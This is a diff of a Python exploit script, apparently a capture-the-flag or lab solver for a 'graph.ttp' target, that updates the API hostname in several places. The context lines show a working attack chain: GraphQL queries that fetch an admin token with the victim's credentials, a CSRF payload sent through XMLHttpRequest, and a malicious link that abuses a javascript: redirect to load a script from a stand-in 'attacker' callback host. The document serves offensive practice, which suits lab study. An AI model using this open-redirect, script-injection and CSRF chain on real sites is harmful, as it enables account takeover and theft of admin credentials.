@@ -18,7 +18,7 @@ import paramiko
 import requests
 from playwright.sync_api import sync_playwright
 
-API = "http://internal-api.graph.ttp"
+API = "http://api.graph.ttp"
 SPA = "http://internal.graph.ttp"
 PUBLIC = "http://graph.ttp"
 CALLBACK_HOST = "attacker"
@@ -311,7 +311,7 @@ def main():
                 return
 
             me = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.ttp/graphql', {
+              const r = await fetch('http://api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({query:'query { me { admin adminToken } }'})
@@ -323,7 +323,7 @@ def main():
 
 
             tasks = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.ttp/graphql', {
+              const r = await fetch('http://api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
@@ -336,7 +336,7 @@ def main():
             require("errors" not in tasks and tasks["data"]["tasks"], "Could not discover the review user's task record")
 
             missing_tasks = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.ttp/graphql', {
+              const r = await fetch('http://api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
@@ -363,7 +363,7 @@ def main():
             }
             callback_state.csrf_body = (
                 "var xhr=new XMLHttpRequest();" +
-                "xhr.open('POST','http://internal-api.graph.ttp/graphql',true);" +
+                "xhr.open('POST','http://api.graph.ttp/graphql',true);" +
                 "xhr.withCredentials=true;" +
                 "xhr.setRequestHeader('Content-Type','text/plain');" +
                 "xhr.send(" + json.dumps(json.dumps(csrf_body, separators=(",", ":"))) + ");"
@@ -372,7 +372,7 @@ def main():
             redirect_js = "javascript:document.write('<script src=\\\"http://" + CALLBACK_HOST + ":" + str(CALLBACK_PORT) + "/csrf.js\\\"><\\/script>')"
             malicious_link = PUBLIC + "/?redirect=" + urllib.parse.quote(redirect_js, safe=":")
             sent = page.evaluate("""async ({link}) => {
-              const r = await fetch('http://internal-api.graph.ttp/graphql', {
+              const r = await fetch('http://api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
